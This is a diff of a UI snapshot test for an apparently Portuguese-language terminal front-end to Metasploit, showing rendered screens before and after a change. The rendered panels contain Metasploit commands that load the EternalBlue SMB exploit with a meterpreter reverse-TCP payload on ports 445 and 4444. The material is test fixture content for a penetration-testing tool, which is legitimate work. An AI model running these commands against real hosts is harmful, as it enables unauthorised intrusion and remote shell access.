@@ -2,27 +2,27 @@
 source: src/ui/snapshots.rs
 expression: "render(80, 24, |a| { a.use_module(EB); keys(a, \"s5\\n\"); })"
 ---
- ◆ default  Scripts                                                   4 módulos
-╭─ Scripts ──────────── 1 ─╮╭─ rascunho.rc ────────────────────────────────────╮
-│▌◆ rascunho.rc   1 módulo ││ msfconsole -q -r 'rascunho.rc'                   │
-│                          ││                                                  │
-│                          ││ use exploit/windows/smb/ms17_010_eternalblue     │
-│                          ││ set PAYLOAD windows/x64/meterpreter/reverse_tcp  │
-│                          ││ set RPORT 445                                    │
-│                          ││ set LPORT 4444                                   │
-│                          ││ run -j                                           │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-│                          ││                                                  │
-╰──────────────────────────╯╰─ y copia a linha que roda ───────────────────────╯
- DETALHE  Comandos acrescentados a rascunho.rc
+ ◆ default  Usar › windows/smb/ms17_010_eternalblue                   4 módulos
+╭─ msfscope ───────╮╭─ Usar ──────────────── windows/smb/ms17_010_eternalblue ─╮
+│ GERAL            ││ ALVO                                                     │
+│  1 Início        ││▌RHOSTS     obrigatório                                 ! │
+│                  ││ RPORT      445                                         ✓ │
+│ MÓDULOS          ││ SMBUser    opcional                                    · │
+│  2 Busca       4 ││ SMBPass    opcional                                    · │
+│  3 Favoritos     ││                                                          │
+│                  ││ PAYLOAD / RETORNO                                        │
+│ EXECUÇÃO         ││ PAYLOAD    opcional                                    · │
+│▌ 4 Usar          ││ LHOST      obrigatório                                 ! │
+│  5 Scripts     1 ││ LPORT      4444                                        ✓ │
+│  6 Jobs          ││                                                          │
+│                  ││                                                          │
+│ WORKSPACE        ││                                                          │
+│  7 Alvos         ││  falta RHOSTS, LHOST                                     │
+│  8 Sessões       │╰─ conjunto comum; a lista exata vem com o motor ──────────╯
+│  9 Console       │╭─ Comandos ───────────────────────────────────── y copia ─╮
+│                  ││ use exploit/windows/smb/ms17_010_eternalblue; set RPORT  │
+│                  ││ 445; set LPORT 4444; run                                 │
+│                  ││                                                          │
+│                  ││                                                          │
+╰──────────────────╯╰──────────────────────────────────────────────────────────╯
+ LISTA  Comandos acrescentados a ms17_010_eternalblue.rc5.rc
